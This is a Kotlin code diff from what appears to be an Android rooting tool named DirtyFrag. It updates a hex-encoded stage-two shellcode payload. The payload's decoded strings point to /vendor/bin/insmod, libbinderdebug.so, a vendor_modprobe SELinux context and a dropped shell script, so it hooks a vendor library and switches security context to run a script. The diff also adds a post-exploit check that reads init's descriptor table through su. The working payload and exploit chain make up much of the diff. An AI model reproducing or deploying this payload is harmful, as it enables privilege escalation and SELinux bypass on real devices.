@@ -236,16 +236,16 @@ object DirtyFrag {
     private val STAGE2_HOOK =
         byteArrayOf(0xff.toByte(), 0xf7.toByte(), 0xe6.toByte(), 0xba.toByte())
     private const val STAGE2_PAYLOAD_HEX =
-        "9fb4142700df01283fd16ff0630021a1c0220023a1277f0000df002835db1120" +
-        "0021002200230024782700df00282cd1022700df00280fd00021002200237227" +
-        "00df82b02ea0009000210191694600220b2700dff82700df6ff063000fa10122" +
-        "a1277f0000df13a11622042700df83b016a000901aa001900020029013a06946" +
-        "00220b2700dff82700df9fbc10b5044600f0d0bc2f6465762f6466002f70726f" +
-        "632f73656c662f617474722f657865630000bf00753a723a76656e646f725f6d" +
-        "6f6470726f62653a733000002f76656e646f722f62696e2f696e736d6f640000" +
-        "2f76656e646f722f6c69622f6c696262696e64657264656275672e736f0000bf" +
-        "2f646174612f757365725f64652f302f696f2e6769746875622e67686f73746c" +
-        "6f636b2e646163652f66696c65732f6466682e73680000bf"
+        "9fb4142700df012841d16ff0630022a1c0220023a1277f0000df002837db0627" +
+        "00df11200021002200230024782700df00282cd1022700df00280fd000210022" +
+        "0023722700df82b02ea0009000210191694600220b2700dff82700df6ff06300" +
+        "0fa10122a1277f0000df13a11622042700df83b016a000901aa0019000200290" +
+        "13a0694600220b2700dff82700df9fbc10b5044600f0cebc2f6465762f646600" +
+        "2f70726f632f73656c662f617474722f657865630000bf00753a723a76656e64" +
+        "6f725f6d6f6470726f62653a733000002f76656e646f722f62696e2f696e736d" +
+        "6f6400002f76656e646f722f6c69622f6c696262696e64657264656275672e73" +
+        "6f0000bf2f646174612f757365725f64652f302f696f2e6769746875622e6768" +
+        "6f73746c6f636b2e646163652f66696c65732f6466682e73680000bf"
 
     fun hookLibcxx(ctx: Context): String = install(
         ctx, "probe", SENTRY_OFF, PROBE_HOOK, PROBE_PAYLOAD_OFF, hexToBytes(PROBE_PAYLOAD_HEX)
@@ -767,6 +767,43 @@ object DirtyFrag {
         return script to "$where  [$syntax]"
     }
 
+    /**
+     * init's descriptor table, checked against the one thing that made a soft
+     * reboot fatal.
+     *
+     * `setprop ctl.restart zygote` is init doing fork+exec, and exec only closes
+     * descriptors that carry O_CLOEXEC -- so anything the payload leaves open in
+     * pid 1 ends up in the new zygote.  Zygote walks its own table before it
+     * forks (FileDescriptorTable::Create -> FileDescriptorInfo::CreateFromFd)
+     * and anything not on the fd_utils.cpp allowlist aborts the thread:
+     *
+     *     JNI FatalError called: (system_server) Not allowlisted (16): ...
+     *
+     * Measured 2026-11-06 02:20 on a boot that had just run the chain: init
+     * fd 16 -> /dev/df with fdinfo flags 00, while init's /dev/null descriptors
+     * read 0400002.  The payload now closes that descriptor; this line is the
+     * judge of that claim and it runs BEFORE anyone tries a soft reboot, so a
+     * regression costs a log line instead of a boot loop plus a hard reboot.
+     *
+     * It needs root, which is exactly what the run just obtained -- and if `su`
+     * is unavailable it says so instead of quietly passing.
+     */
+    private fun initFdInvariant(): String {
+        val out = runCatching { JailbreakActions.suExec("ls -l /proc/1/fd 2>&1", 4_000) }
+            .getOrNull() ?: return "df-init-fd: cannot read /proc/1/fd (no su)"
+        val legit = listOf("/dev/null", "/dev/kmsg", "/dev/device-mapper", "/proc/1/mounts")
+        val unexpected = out.lineSequence()
+            .mapNotNull { line -> line.substringAfter("->", "").trim().ifEmpty { null } }
+            .filterNot { p ->
+                p.startsWith("socket:") || p.startsWith("anon_inode:") || p.startsWith("mnt:") ||
+                    legit.any { p.startsWith(it) }
+            }
+            .toList()
+        val n = out.lineSequence().count { it.contains("->") }
+        return if (unexpected.isEmpty()) "df-init-fd: clean ($n fds, nothing outside the allowlist)"
+        else "df-init-fd: LEAKED $unexpected -- do NOT soft reboot, hard reboot instead"
+    }
+
     fun runChain(ctx: Context, log: (String) -> Unit) {
         val h = writeHandoff(ctx)
         val script = h?.first
@@ -796,6 +833,7 @@ object DirtyFrag {
         val elapsed = System.currentTimeMillis() - t0
         log("df-chain: script finished=$finished after $elapsed ms")
         log(restorePatches(ctx))
+        log(initFdInvariant())
 
         // The chip reads RootProbe, and its rungs are the payload's file channel
         // and beacons -- none of which a df run leaves behind.  Re-probe live so
